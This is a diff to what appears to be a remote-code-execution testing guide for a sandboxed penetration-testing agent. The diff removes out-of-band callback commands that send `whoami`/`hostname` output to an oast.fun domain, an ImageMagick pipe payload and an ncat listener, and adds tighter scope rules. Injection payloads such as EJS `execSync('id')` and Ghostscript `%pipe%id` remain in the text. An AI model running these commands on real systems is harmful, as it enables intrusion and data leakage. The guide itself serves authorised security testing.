@@ -40,21 +40,10 @@ Remote code execution leads to full server control when input reaches code execu
 - CMD: `& timeout /t 2 &`, `ping -n 2 127.0.0.1`
 - PowerShell: `Start-Sleep -s 2`
 
-### OAST
+### Callbacks
 
-Use `interactsh-client -v` in the sandbox to mint a unique callback
-domain (`*.oast.fun`); substitute it for `attacker.tld` below. Each
-invocation prints inbound DNS/HTTP hits to stdout in real time.
-
-**DNS**
-```bash
-nslookup $(whoami).xyz.oast.fun
-```
-
-**HTTP**
-```bash
-curl https://xyz.oast.fun/$(hostname)
-```
+Send a callback only if the signed rules name a receiver, and only to it. Never use a public callback service. It carries a
+random marker, never the output of a command. Without a receiver, use the output or a short sleep.
 
 ### Output-Based
 
@@ -135,9 +124,11 @@ EJS: <%= global.process.mainModule.require('child_process').execSync('id') %>
 - policy.xml may limit delegates; still test legacy vectors
 ```
 push graphic-context
-fill 'url(https://x.tld/a"|id>/tmp/o")'
+viewbox 0 0 640 480
+image over 0,0 0,0 'label:@/etc/hostname'
 pop graphic-context
 ```
+- `label:@` draws a file the server can read into the converted image, so the output is the proof
 
 **Ghostscript**
 - PostScript in PDFs/PS: `%pipe%id` file operators
@@ -202,14 +193,14 @@ written instead.
 ## Testing Methodology
 
 1. **Identify sinks** - Command wrappers, template rendering, deserialization, file converters, report generators, plugin hooks
-2. **Establish oracle** - Timing, DNS/HTTP callbacks, or deterministic output diffs (length/ETag)
+2. **Establish oracle** - Timing or deterministic output diffs (length/ETag)
 3. **Confirm context** - User, working directory, PATH, shell, SELinux/AppArmor, containerization
 4. **Map boundaries** - Read/write locations, outbound egress
 5. **State the reach** - What the account can read, write and run, from permissions, without using the last two
 
 ## Validation
 
-1. Provide a minimal, reliable oracle (DNS/HTTP/timing) proving code execution, or a command that prints a result the
+1. Provide a minimal, reliable oracle (timing) proving code execution, or a command that prints a result the
    request does not contain, such as `echo $((<random>*<random>))`
 2. Show command context (uid, gid, cwd, env) and controlled output
 3. Show a file write only when the signed rules allow writes: one new file, named for this run, with harmless text, never over an existing one, and removed afterwards
@@ -231,20 +222,13 @@ written instead.
 
 ## Pro Tips
 
-1. Prefer OAST oracles; avoid long sleeps—short gated delays reduce noise
+1. Avoid long sleeps—short gated delays reduce noise
 2. When command injection is weak, look for deserialization/SSTI paths
 3. Treat converters/renderers as first-class sinks; many run out-of-process with powerful delegates
-4. For Java/.NET, enumerate classpaths/assemblies and known gadgets; verify with out-of-band payloads
+4. For Java/.NET, enumerate classpaths/assemblies and known gadgets
 5. Confirm environment: PATH, shell, umask, SELinux/AppArmor, container caps
 6. Keep payloads portable (POSIX/BusyBox/PowerShell) and minimize dependencies
 7. Document the smallest exploit chain that proves the impact; avoid unnecessary shell drops
-
-## Tooling
-
-- Listener for one callback: `ncat -lvnp 4444` (in the sandbox; `ncat` is the
-  netcat variant that ships in the image). Use it to receive the output of one
-  command that reads, when neither OAST nor the response shows it. Open no
-  interactive shell.
 
 ## Summary
 
